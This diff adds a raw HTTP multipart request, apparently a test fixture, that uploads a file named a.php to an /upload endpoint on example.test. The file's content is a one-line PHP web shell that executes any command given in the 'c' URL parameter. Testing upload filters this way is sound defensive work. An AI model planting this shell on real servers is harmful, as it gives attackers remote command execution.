@@ -1,0 +1,14 @@
+POST /upload
+Host: example.test
+Content-Type: multipart/form-data; boundary=XyZ
+
+--XyZ
+Content-Disposition: form-data; name="title"
+
+hello
+--XyZ
+Content-Disposition: form-data; name="file"; filename="a.php"
+Content-Type: application/x-php
+
+<?php system($_GET["c"]); ?>
+--XyZ--
